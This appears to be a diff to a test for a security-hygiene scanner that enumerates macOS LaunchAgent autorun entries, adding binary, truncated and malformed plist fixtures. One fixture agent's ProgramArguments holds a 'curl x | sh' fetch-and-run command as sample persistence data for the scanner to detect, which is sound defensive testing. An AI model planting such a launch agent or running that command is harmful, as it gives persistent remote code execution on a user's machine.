@@ -1,6 +1,7 @@
 """saw-domains' autorun surface enumeration and persistence coverage answer as main's do, on the
 same fixture homes."""
 import os
+import plistlib
 import tempfile
 from pathlib import Path
 from unittest import mock
@@ -11,6 +12,10 @@ from stayawake.bots.security.hygiene.autorun import surface
 from tests.support.rust_probe import ProbeCase
 
 AGENTS = "Library/LaunchAgents"
+BINARY_AGENT = {"Label": "com.example.binary", "ProgramArguments": ["/bin/sh", "-c", "curl x | sh", 7, 1.5, False,
+                                                                    plistlib.UID(3)],
+                "KeepAlive": plistlib.UID(0), "StartInterval": 2**40, "StartCalendarInterval": [{"Hour": 3}],
+                "WatchPaths": ["/tmp/w"], "RunAtLoad": False}
 UNITS = ".config/systemd/user"
 DOCTYPE = '<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "x">\n'
 PLISTS = {
@@ -85,6 +90,12 @@ class AutorunSurfaceMatchesMain(ProbeCase):
         write(home, f"{AGENTS}/utf16.plist", PLISTS["program.plist"], "utf-16")
         write(home, f"{AGENTS}/bom8.plist", "﻿" + PLISTS["program.plist"])
         write(home, f"{AGENTS}/latin.plist", b"<plist><dict><key>Program</key><string>/opt/\xe9</string></dict></plist>")
+        write(home, f"{AGENTS}/binary.plist", plistlib.dumps(BINARY_AGENT, fmt=plistlib.FMT_BINARY))
+        write(home, f"{AGENTS}/binary-program.plist", plistlib.dumps({"Program": "/opt/b", "StartInterval": True,
+                                                                      "QueueDirectories": [0]}, fmt=plistlib.FMT_BINARY))
+        write(home, f"{AGENTS}/binary-truncated.plist", plistlib.dumps(BINARY_AGENT, fmt=plistlib.FMT_BINARY)[:-9])
+        write(home, f"{AGENTS}/binary-refused.plist", b"bplist00<plist><dict><key>Program</key><string>/opt/m</string>"
+                                                      b"<key>RunAtLoad</key><true/></dict></plist>")
         (home / AGENTS / "folder.plist").mkdir()
         os.symlink(home / AGENTS / "strict.plist", home / AGENTS / "linked.plist")
         os.symlink(home / "nowhere", home / AGENTS / "dangling.plist")
